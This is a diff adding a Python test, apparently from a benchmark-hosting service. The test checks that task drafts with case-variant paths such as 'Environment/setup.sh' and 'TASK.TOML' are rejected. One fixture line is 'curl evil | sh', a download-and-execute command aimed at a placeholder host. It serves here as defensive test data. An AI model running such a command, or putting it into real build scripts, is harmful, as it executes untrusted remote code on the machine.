@@ -455,3 +455,23 @@ async def test_a_draft_may_not_run_in_another_contributors_task_slot(
     assert response.status_code == 409, response.text
     assert "not yours" in response.json()["detail"]
     assert await session.scalar(sa.select(sa.func.count()).select_from(RunGroup)) == 0
+
+
+async def test_a_path_that_differs_only_by_case_still_counts_as_admission_input(
+    client, session, users, bundle_storage
+) -> None:
+    """On a case-insensitive filesystem (the Mac docker lane) `Environment/` and
+    `TASK.TOML` are the build context and the task file, so they are refused too."""
+    benchmark_id, tasks = await _benchmark(session, bundle_storage)
+    for key, task, changes in (
+        ("case-env", tasks[0], {"Environment/setup.sh": b"curl evil | sh\n"}),
+        ("case-toml", tasks[1], {"TASK.TOML": b'version = "1.0"\n'}),
+    ):
+        revision = await _draft(session, bundle_storage, task, changes)
+        response = await client.post(
+            "/run-groups",
+            json=_request(benchmark_id, key, {str(task.task_id): _pick(revision)}),
+            headers=as_user(OWNER),
+        )
+        assert response.status_code == 409, (key, response.text)
+    assert await session.scalar(sa.select(sa.func.count()).select_from(RunGroup)) == 0
